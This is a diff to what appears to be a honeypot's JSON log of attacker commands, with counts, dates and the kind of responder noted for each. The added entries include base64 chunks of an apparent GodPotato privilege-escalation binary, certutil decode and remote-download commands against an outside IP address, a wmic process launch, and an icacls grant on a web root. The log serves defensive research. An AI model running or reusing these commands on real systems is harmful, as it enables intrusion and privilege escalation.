+      "command": "echo b2tlblR5cGUAR2V0VG9rZW5UeXBlAGdldFRva2VuVHlwZQB0b2tlblR5cGUAZ2V0X0xvZ29uVHlwZQBzZXRfTG9nb25UeXBlAFVuZGVmaW5lZExvZ29uVHlwZQBsb2dvblR5cGUAZ2V0X0F1dGhlbnRpY2F0aW9uVHlwZQBzZXRfQXV0aGVudGljYXRpb25UeXBlAEdldEF1dGhlbnRpY2F0aW9uVHlwZQBnZXRfVG9rZW5",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo b8YAAAoGAnu9AQAECxIBKJMAAApvlAAACgJ7vgEABAZvCwEABgZvxwAACnQ4AAABb5gAAAoqPgJzoQAABg8BBCi2AAAGKkoCc78AAAp+vwEABAMovgAABioeAigUAAAKKkJyKhUAcHOrAAAKgL8BAAQqHgJ7wAEABCoiAgN9wAEABCoeAnvBAQAEKiICA33BAQAEKh4Ce8IBAAQqIgIDfcIBAAQqHgJ7wwEABCoiAgN9wwE",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ez4BAAQqIgIDfT4BAAQqHgJ7PwEABCoiAgN9PwEABCoeAigUAAAKKhswBAATAAAAAwAAEQIDBAUoWAAABgreBSYUCt4ABioAARAAAAAAAAAMDAAFHwAAARMwBgB2AQAABAAAEXNWAAAGCgUoWQAABgsHFCgjAAAKLAIUKgYH0EUAAAEoGwAACm8kAAAKbyUAAApvNwAABgYHbyUAAApvMwAABgZyAQAAcAUoWgAABigmAAA",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo fhUAAAoKFgsCHwkSABIBKCcAAAYsDwYoLQAACgYoIAAAChdYKhYqABMwBADJAAAACgAAEX4VAAAKChYLAh8KEgASASgnAAAGOZ0AAAAG0BYAAAIoGwAACigdAAAKpRYAAAIGKCAAAAp7CQEABAwIe44AAARqIOYDAABqLm1+FQAACg0SAhIDKBsAAAZ+0AAABDNXCdATAAACKBsAAAooHQAACqUTAAACEwQSBHzEAAAE/hY",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo oAGkTAAAAACDAC8ALAygAQAAAAADAIYYIS5gBKEBAAAAAAMAxgF1F/kKowEAAAAAAwDGAXAXSwynAQAAAAADAMYBZhdZDK0BAAAAAAMAhhghLmAErgEAAAAAAwDGAXUXAQuwAQAAAAADAMYBcBdgDLUBAAAAAAMAxgFmF1kMvAEAAAAAAwCGGCEuYAS9AQAAAAADAMYBdRcKC78BAAAAAAMAxgFwF28MxQEAAAAAAwDGAWY",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo wA8AcChHAAAKObYBAAACB2+PAAAKKHUAAAZzkAAACgwIc5EAAAol0DsAAAIoGwAACigcAAAKb5IAAAolfkkBAAQTCBIIKJMAAApvlAAACm+VAAAKB2+WAAAKjUwAAAENB2+PAAAKCRYJjmkolwAACgkIb5gAAAoomwAABhMEB2+PAAAKEwkSCSgZAAAKEQQWb5kAAApqWHMaAAAK0DsAAAIoGwAACigdAAAKpTsAAAIle9E",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo yAUJAHgAzQUJAHwA0gUJAIAAfQUJAIQAggUJAIgAkQUJAIwA1wUJAJAA3AUJAJQA4QUJAJgA5gUJAJwA6wUJAKAA8AUJAKQA9QUJAKgA+gUJAKwA/wUJALAABAYJALQACQYJALgADgYJALwAEwYJAMAAGAYJAMQAHQYIAMwAeAUIANAAmwUIANQAoAUIANgAIgYIANwApQUIAOAAJwYIAOQALAYIAOgAMQYIAOwAqgUIAPA",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -15495,6 +15891,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-23",
+      "answered_by": "llm"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w01954.cmd\"",
+      "category": "execution",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "llm"
     },
     {
@@ -53946,6 +54351,24 @@
       "answered_by": "llm"
     },
     {
+      "command": "C:\\Windows\\Temp\\gp.exe -cmd \"cmd /c icacls C:\\inetpub\\wwwroot /grant IIS_IUSRS:(M)\"",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "agent"
+    },
+    {
+      "command": "certutil -decode C:\\Windows\\Temp\\gp.b64 C:\\Windows\\Temp\\gp.exe",
+      "category": "download",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "certutil -urlcache -f http://192.3.73.153/zdl/w3_mrmcoreR.dll C:\\Windows\\Temp\\mrmcoreR.dll 2\u003e\u00261 \u0026 rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
       "category": "download",
       "times_seen": 2,
@@ -54069,6 +54492,24 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
+      "command": "dir C:\\inetpub\\wwwroot\\wtest.txt",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "dir C:\\inetpub\\wwwroot\\wtest2.txt",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -56232,6 +56673,42 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo ACAAIAANAAoAIAAgAEYARgBGACAAIAAgAEYARgBGACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIABGAEYARgAgACAARgBGAEYAIAAgACAARgBGAEYAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIABGAEYARgAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIABGAEYARgAgACAAIAAgACAAIAA",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAADQAKACAAIAAgACAARgBGAEYARgBGACAAIAAgACAAIAAgACAAIAAgACAAIAAgACAAIAA",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ACAAIAAgACAAIAAgACAAIAAgAEYARgBGAEYARgAgACAAIAAgAEYARgBGACAAIAAgACAAIABGAEYARgAgACAAIABGAEYARgBGACAADQAKACAARgBGAEYARgAgACAAIABGAEYARgAgAEYARgBGACAAIAAgAEYARgBGAEYARgBGAEYAIAAgACAARgBGAEYAIAAgAEYARgBGACAAIAAgACAAIAAgAEYARgBGAEYAIAAgACAARgB",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ACAARgBGAEYARgBGAEYARgAgACAARgBGAEYAIAAgACAAIAAgACAAIAAgACAARgBGAEYARgBGACAAIAAgACAAIAAgACAARgBGAEYARgBGACAAIAAgAEYARgBGAEYARgBGAEYARgAgACAAIAAgACAARgBGAEYARgAgACAAIAAgACAARgBGAEYARgAgACAAIAAgAA0ACgAAE0cAbwBkAFAAbwB0AGEAdABvAAAVRQB4AGMAZQB",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo ACwCIQIEdgIqAAEVAwAVYhFwEGAAAAESAQAS4gAAGRwBAA3CAAAUBQMAWAAAABkcAQAN4gAAFAUDAGgAAAAZLAIAGgEXABQFAwCgAAAAAQQBAARiAAABEwEAE8IAAAEKAgAKcgZwARIDABIBEgALcAAAARgBABjCAAABEgEAEkIAABENAQANogAA6BsDAJAICAAomQgIAJ8ICAACDjAfBgAGAABWAkQAAAARGAEAGGIAAOgbAwC4CAgAKMEICADHCAgAAg5gGAYABgAAkAL8AAAAGQkBAAliAADoGwMA4AgIAHjtCAgA8AgIAP8ICAAECBACAAAC+AgIAAIBgAAeBgAGAAASAsUCAAAZCgIACjIGUOgbAwAYCQgAaSIJCAAkCQgAcAIIAgACABkSBAASAR8AC3AKYOgbAwA8CQgAOEkJCABWCQgAZQkIAAgOYBsGAC6AGwYAUFgCBAQGXgkIAAIBgKAbBgAOAABgArYEHgIcBo0EAoYAAAAAAQoCAApSBlAZEwQAEwEfAAxwC2DoGwMAlAkIADhJCQgAoQkIALAJCAACBAQGqQkIAAIBgPAbBgAOAABiArYEHgIcBpUEAoYAGQkBAAmiAADoGwMA0AkIADjdCQgA5QkIAPQJCAAGDoAeBgAoMAICAgTtCQgAAgGAoB4GAAoAAJICMgRAAmAAAAEKAgAKMgZQEQ0BAA1iAADoGwMAGAoIACghCggALAoIAAQOkBgGAC7AGAYACAAAfgJgBMIAAAAAARMBABO",
       "category": "other",
       "times_seen": 2,
@@ -56427,6 +56904,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo AGwAaQB6AGUAZAAAD28AYgBqAHIAZQBmADoAAAM6AAAtWwAqAF0AIABEAEMATwBNACAAbwBiAGoAIABHAFUASQBEADoAIAB7ADAAfQAALVsAKgBdACAARABDAE8ATQAgAG8AYgBqACAASQBQAEkARAA6ACAAewAwAH0AADVbACoAXQAgAEQAQwBPAE0AIABvAGIAagAgAE8AWABJAEQAOgAgADAAeAB7ADAAOgB4AH0AADN",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -56940,6 +57426,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo AgESgJUOBSAAEoCRBiABARKAgAUgAggYGAcgBAgYGBgYCCAFCBgYGBgYCSAGCBgYGBgYGAogBwgYGBgYGBgYCyAICBgYGBgYGBgYDCAJCBgYGBgYGBgYGA0gCggYGBgYGBgYGBgYDiALCBgYGBgYGBgYGBgYDyAMCBgYGBgYGBgYGBgYGBAgDQgYGBgYGBgYGBgYGBgYESAOCBgYGBgYGBgYGBgYGBgYBgABHQgdBQwAAhU",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -57942,6 +58437,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo EYENBgABCBKArQcAAhwYEoCtAyAACAQAARgOBAABARgCBg4FAAIOGAgEBwESbA4HBxJsEoCBCRE8DhgSZQkAAgISgIESgIEIIAESgRkSgK0DIAAOBgACDg4dDgcHAwkYEoCBBAABGBgEIAEBGBAHBxUSgIUBDhgSgIEJCAgIBhUSgIUBDgQAAQgYBSABARMABSAAHRMABgcDGAkRQAUHAxgJCAcAAhwSgK0IBAcCGAkJBwU",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo EgAe8hRQARYKABZUDgAWNA0AFlIS8BDgDsAMcAtgGR8FAA00bQANAWgABnAAABQFAwAwAwAAARcKABc0EAAXchDwDuAM0ArACHAHYAZQAQwCAAxyCDABEAQAEDQKABByDHABEQIAEXIKUAEZCgAZZBEAGTQQABlyEvAQ4A7QDHALUBEPBAAPNAYADzILcDgeAwABAAAAOUsEAERLBACSKAYAAAAAABkxDQAfZBsAH1QaAB80GQAfARIAGPAW4BTQEsAQcAAAFAUDAIgAAAABDwYAD3QDAApkAgAFNAEAAAAAAAEAAAABGQoAGWQWABk0FQAZ0hLwEOAOwAxwC1ABHwwAH3QTAB9kEgAfNBAAH5IY8BbgFNASwBBQGScLRRk0FwAVQxDSDPAK4AjQBsAEcANgAlAAABQFAwBgAAAAARMIABM0DAATUgzwCuAIcAdgBlARDQEABGIAAGAbAwC4UwcAAQ8EAA80BgAPMgtwARgKABhkDAAYVAsAGDQKABhSFPAS4BBwARUIABV0DAAVZAsAFTQKABVyEeAZDwIABlICMGAbAwDgUwcApH4EAP////8ZHgQAHjQMABGSClBgGwMACFQHAAAAAADufQQAAAAAAAkGAgAGUgIwOB4DAAEAAACpfAQA93wEAKwoBgBCfQQAEQ8EAA80BgAPMgtwOB4DAAEAAABtfAQAdnwEAJIoBgAAAAAAAQ8GAA/kAwAKdAIABTQBAAERAgARsgpQGS0KABwBTQAN8AvgCdAHwAV",
       "category": "other",
       "times_seen": 2,
@@ -58353,6 +58857,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ICA8L3NlY3VyaXR5Pg0KICA8L3RydXN0SW5mbz4NCjwvYXNzZW1ibHk+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAPAAAAwAAABgNQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -58878,6 +59391,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo JUQAOgAoAEEAOwBPAEkAQwBJADsARwBBADsAOwA7AFcARAApAAATXABcAC4AXABwAGkAcABlAFwAAB1cAHAAaQBwAGUAXABlAHAAbQBhAHAAcABlAHIAAClbACoAXQAgAEMAcgBlAGEAdABlAE4AYQBtAGUAZABQAGkAcABlACAAACdbACoAXQAgAFAAaQBwAGUAIABDAG8AbgBuAGUAYwB0AGUAZAAhAABBWwAqAF0AIAB",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo JnwAAEiNTCQw6Kzm//9Ii1wkOEiDxCBfw8xIiVwkCFdIg+wgSIvaSIv5M9IzyeiTXAEASIXASI0NVbUDAEgPRMFIjU9ISIvQ6JX9//9Ihdt0DUiL0zPJ6GpcAQBIi9hIhdtIjQXpNAQASI1PWEgPRNhIi9NIi1wkMEiDxCBf6V/9///MzMxIg+woSItRSEiF0nQHM8noLFwBAEiDxCjDzMzMSIlcJAhXSIPsIECK+bk4AAAA6PkNAAAz0kiJRCQ4SIvYSIXAdDjHQAgBAAAASI1LKEiJUxBIjQVcNAQASIlTGIlTIEiJA0CIeyRIiRGIUQhIjRVZNAQA6OT8///rA0iL2kiLw0iLXCQwSIPEIF/DzEBTSIPsIIA9O5EFAABIi9l1E0iNDVcAAADGBSiRBQAB6NsGAABIiR0UkQUASIPEIFvDzMxIg+woSIsJSIXJdClIiwFIi0AQ/xWTQgMATIvASIXAdBRIiwi6AQAAAEiLAUmLyP8Vd0IDAEiDxCjDzMxIg+woM9JIjUwkMOiw5P//SI0NuZAFAOio////SI1MJDBIxwWkkAUAAAAAAOgH5f//SIPEKMPMzEiJXCQIV0iD7CBIi9nodlsBALoCAAAAiQO5AAEAAOg9egAASIlDCEiL+EiFwHRg6CRbAQC5BAAAAI1RfA8QAA8RBw8QSBAPEU8QDxBAIA8RRyAPEEgwDxFPMA8QQEAPEUdADxBIUA8RT1APEEBgDxFHYEgD+g8QSHBIA8IPEU/wSIPpAXW",
       "category": "other",
       "times_seen": 2,
@@ -59118,6 +59640,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo Mc6cAp1TAICKLgGAhFN5c3RlbS5TZWN1cml0eS5QZXJtaXNzaW9ucy5TZWN1cml0eVBlcm1pc3Npb25BdHRyaWJ1dGUsIG1zY29ybGliLCBWZXJzaW9uPTQuMC4wLjAsIEN1bHR1cmU9bmV1dHJhbCwgUHVibGljS2V5VG9rZW49Yjc3YTVjNTYxOTM0ZTA4OQEAAQIBFQEWAgYJAwYRCAIGCAIGAgMGERwDBhEgAwYRJAM",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -60939,6 +61470,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo T2Zmc2V0AEZtdFN0cmluZ09mZnNldABTZWN1cml0eU9mZnNldAB3YWl0AFNwbGl0AENvbW1pdABnZXRfRGVmYXVsdABUb2tlbkVsZXZhdGlvblR5cGVEZWZhdWx0AElBc3luY1Jlc3VsdAByZXN1bHQASW1wZXJzb25hdGVOYW1lZFBpcGVDbGllbnQAbHBFbnZpcm9ubWVudABDb21wb25lbnQAZ2V0X0N1cnJlbnQAR2V",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo T75219\u003e C:/ProgramData/wuauclt.tmp",
       "category": "other",
       "times_seen": 2,
@@ -61443,6 +61983,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo TnVtRW50cmllcwBUb2tlbkNhcGFiaWxpdGllcwBHZXRQcm9wZXJ0aWVzAEdldE51bWJlck9mSGFuZGxlcwBiSW5oZXJpdEhhbmRsZXMAZXhhbXBsZXMAZ2V0X01vZHVsZXMAUHJvY2Vzc1RpbWVzAFN5c3RlbS5SdW50aW1lLkludGVyb3BTZXJ2aWNlcy5Db21UeXBlcwBscFRocmVhZEF0dHJpYnV0ZXMASW52YWxpZEF",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo U41wAethg/4BdRhIg/hAc3Rmg/9fdG5IjY2AAAAAjVY/6yKD/gJ1XUiD+BBzV2aF/3QGZoP/LHVMSI2NAAEAALoQAAAATIvITIvD6C7CAACFwHVNZoP/LA+EKP///2aF/w+EH////0mNXgL/xkiNFRrQAgBIi8voEvkAAEiFwA+FR////4PI/0iLXCRQSItsJFhIi3QkYEiDxDBBX0FeX8NFM8lMiXwkIEUzwDPSM8no3db+/8xAU0iD7CCL2ehfKgAARIuAqAMAAEGL0IDiAvbaG8mD+/90NoXbdDmD+wF0IIP7AnQV6LLQ///HABYAAADoe9b+/4PI/+sdQYPg/esEQYPIAkSJgKgDAADrB4MNuN8DAP+NQQJIg8QgW8PMzMxIg+woSIXSD4SsAAAASIXJD4SjAAAASDvKD4SaAAAAuAIAAABMi8FEjUh+DxACQQ8RAA8QShBBDxFIEA8QQiBBDxFAIA8QSjBBDxFIMA8QQkBBDxFAQA8QSlBBDxFIUA8QQmBBDxFAYE0DwQ8QSnBJA9FBDxFI8EiD6AF1rg8QAkEPEQAPEEoQQQ8RSBAPEEIgQQ8RQCAPEEowQQ8RSDAPEEJAQQ8RQEBIi0JQSYlAUINhEADoa/gAAEiDxCjDzMxAVVNWV0FUQVVBVkFXSI2sJJj+//9IgexoAgAASIsFedkDAEgzxEiJhVABAABIi73QAQAARTP/SIu12AEAAEmLwEiJRCRwTYvpSIlUJHhMi/JIiXwkYEiL2UiJdCR",
       "category": "other",
       "times_seen": 2,
@@ -61560,6 +62109,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo W2",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo WAEPhJYAAABIi0cIi/tIwfkID7bJD7cUSMHqD8H/CIXSdDhAiHwkaEG5AgAAAIhcJGnGRCRqAOsxSIvLSIX/dceL+8H/COjZWQEAQA+2zw+3FEiB4gCAAADrxIhcJGhBuQEAAADGRCRpAMdEJDgBAAAASI1EJHCJbCQwTI1EJGjHRCQoAwAAALoAAQAASIvOSIlEJCDoxgQAAIXAdQSLw+sUg/gBD7ZEJHB0Cg+2TCRxweAIC8FIi1wkYEiDxEBfXl3DzEiJXCQISIlsJBBIiXQkGFdIg+wgD1fAM8APEQFIi9kPEUEQSIlBIIlBKOhhWQEAiQPovlkBAIlDBOiCWQEAM+1Ii0gQi8VIhckPlMCJQwhIhcl0OYv9i/XoA1kBAGY5KH0aTIvGi89JwfgDg+EHQQ+2VBgMD6vKQYhUGAz/x0j/xkiDwAKB/wABAAB80EiLbCQ4SIvDSItcJDBIi3QkQEiDxCBfw8zMzEiJXCQISIlsJCBWV0FWSIPsQEhj2UiL+kiF0nUT6PZYAQBIi2gQ6L1YAQBEi/DrB0iLahhEizJIhe11EY1Ln4P5GY1D4A9Hw+nfAAAAvgIAAACB+wABAABzUkiF/3URi8voGmgAAIXAD4SmAAAA60RIi0cISIvLQIQ0WA+EkwAAAEiLRwiL+0jB+QgPtskPtxRIweoPwf8IhdJ0MkCIfCRoiFwkacZEJGoA6zBIi8tIhf91zYv7wf8I6PpXAQBAD7bPD7cUSIHiAIAAAOvKiFwkaL4",
       "category": "other",
       "times_seen": 2,
@@ -61575,6 +62133,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo WT",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -61821,6 +62388,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo Y2tJbmRleABpbmRleABJQmluZEN0eABDcmVhdGVCaW5kQ3R4AGJpbmRDdHgAU3VuZGF5AFRvQnl0ZUFycmF5AER1YWxTdHJpbmdBcnJheQBkdWFsU3RyaW5nQXJyYXkAVG9BcnJheQBnZXRfSXNBcnJheQBUb2tlbkF1ZGl0UG9saWN5AFRva2VuTWFuZGF0b3J5UG9saWN5AENvbnNpc3RlbmN5AENvcHkAVG9rZW5Qcml",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo Y3RUeXBlSW5mb3JtYXRpb24ATnRRdWVyeVN5c3RlbUluZm9ybWF0aW9uAEdldFRva2VuSW5mb3JtYXRpb24AT2JqZWN0QWxsVHlwZXNJbmZvcm1hdGlvbgBUb2tlbkFjY2Vzc0luZm9ybWF0aW9uAGxwUHJvY2Vzc0luZm9ybWF0aW9uAHByb2Nlc3NJbmZvcm1hdGlvbgBPYmplY3RJbmZvcm1hdGlvbgBQcm9jZXNzTGR",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo YAEAAOivXfv/SIPEIF3DQFVIg+wgSIvqSI2NIAEAAOiUXfv/SIPEIF3DSI2KMAAAAOkitfz/QFVIg+wgSIvqSIvRSIsJiwno6Ez+/5BIg8QgXcPMQFVIg+wgSIvqgH0gAHUWTItNeEyLRXBIi1VoSItNYOh83Pz/kEiDxCBdw8xAU1VIg+woSIvqSIlNMEiLRTBIiwhIiU0oSItFKIE4Y3Nt4HQMx0UgAAAAAItFIOsi6Lb6/P9Ii00oSIkISItFMEiLWAjotvr8/0iJGOh6dv7/kEiDxChdW8PMQFVIi+pIiwEzyYE4BQAAwA+UwYvBXcPMQFNVV0iD7EBIi+pIiU1I6C39/P9Ii01wSIlIcEiLvYgAAABIi18I6BX9/P9IiVhgSItFSEiLCEiLWTjoAf38/0iJWGhIi01IxkQkOAFIx0QkMAAAAADHRCQoAAAAAEiLhZAAAABIiUQkIEyLz0yLhYAAAABIi1V4SIsJ6Fke/f/ovPz8/0jHQHAAAAAAx0VAAQAAAMdFRAEAAACLRURIg8RAX11bw8xAU1VXSIPsQEiL6kiJTUjohvz8/0iLTXBIiUhwSIu9iAAAAEiLXwjobvz8/0iJWGBIi0VISIsISItZOOha/Pz/SIlYaOhR/Pz/i42oAAAAiUh4SItNSMZEJDgBSMdEJDAAAAAAx0QkKAAAAABIi4WQAAAASIlEJCBMi89Mi4WAAAAASItVeEiLCeisHf3/6Af8/P9Ix0BwAAAAAMdFQAEAAADHRUQ",
       "category": "other",
       "times_seen": 2,
@@ -61938,6 +62523,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo YnVmZmVyAEdvZFBvdGF0b1VubWFyc2hhbFRyaWdnZXIAU2VjdXJpdHlJZGVudGlmaWVyAElNb25pa2VyAENyZWF0ZU9ianJlZk1vbmlrZXIAcHBNb25pa2VyAG1vbmlrZXIASGFuZGxlcgBUb2tlbklzTGVzc1ByaXZpbGVnZWRBcHBDb250YWluZXIAVG9rZW5Jc0FwcENvbnRhaW5lcgBUb2tlbk93bmVyAEltcGVyc29",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo Ywh0C0g7Qwh2BUGKzOsjTIsDSYtAEEk7QAh07ooISP/ASYlAEID5eHQ+gPlYdDmKVUhIi0MQSP/ISIlDEEw5Ywh0Bkg7Qwh3W/7BgPkBdlRIiwtIi0EQSDsBdEhI/8hIiUEQilVI6zxIi0MQQbcBSP/ASIlDEEw5Ywh0C0g7Qwh2BUGK1OsWSIsLSItBEEg7QQh07ooQSP/ASIlBEIhVSEyJTeBFM8lNjXUISYv2RYrRgPowdUBBsgFIi0MQSP/ASIlDEEw5Swh0Bkg7Qwh3IEiLC0iLQRBIO0EIdBOKEEj/wEiJQRCIVUiA+jB0y+sGQYrRiFVIQYrH9thFG8BBg+AGQYPACY1C0DwJdwgPvsKD6DDrIY1CnzwZdwgPvsKD6FfrEo1CvzwZdwgPvsKD6DfrA4PI/0E7wHdHQbIBSTvzdAWIBkj/xkiLQxBB/8RI/8BIiUMQTDlLCHQLSDtDCHYFQYrR6xZIiwtIi0EQSDtBCHTuihBI/8BIiUEQiFVI64RIiwdIi4j4AAAASIsBOhAPhSEBAABIi0MQSP/ASIlDEEw5Swh0C0g7Qwh2BUGK0esWSIsLSItBEEg7QQh07ooQSP/ASIlBEIhVSIrKSTv2dU2A+jB1SEGyAUiLQxBB/8xI/8BIiUMQTDlLCHQGSDtDCHciSIsTSItCEEg7Qgh0FYoISP/ASIlCEIrRiE1IgPkwdMbrCUGKyUGK0YhNSEGKx0SKwfbYRRvJQYPhBkGDwQmA+TB8DkGA+Dl/CA+",
       "category": "other",
       "times_seen": 2,
@@ -62001,6 +62595,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo ZQByAHMAaQBvAG4AAAAAADEALgAwAC4AMAAuADAAAAA8AA4AAQBJAG4AdABlAHIAbgBhAGwATgBhAG0AZQAAAEcAbwBkAFAAbwB0AGEAdABvAC4AZQB4AGUAAABIABIAAQBMAGUAZwBhAGwAQwBvAHAAeQByAGkAZwBoAHQAAABDAG8AcAB5AHIAaQBnAGgAdAAgAKkAIAAgADIAMAAyADIAAAAqAAEAAQBMAGUAZwBhAGw",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
